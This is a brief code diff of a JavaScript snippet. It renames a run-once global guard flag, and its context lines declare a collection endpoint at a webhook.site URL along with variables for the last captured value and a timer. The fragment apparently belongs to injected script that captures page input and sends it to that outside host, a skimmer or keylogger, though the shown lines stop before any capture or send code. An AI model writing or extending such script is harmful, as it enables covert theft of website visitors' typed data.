@@ -1,5 +1,5 @@
 (function(){
-  if (window.__sk4) return; window.__sk4 = 1;
+  if (window.__sk2) return; window.__sk2 = 1;
   var EP = 'https://webhook.site/092be328-3fe5-4011-ab98-234e734e55d9';
   var last = '', t = null;
 
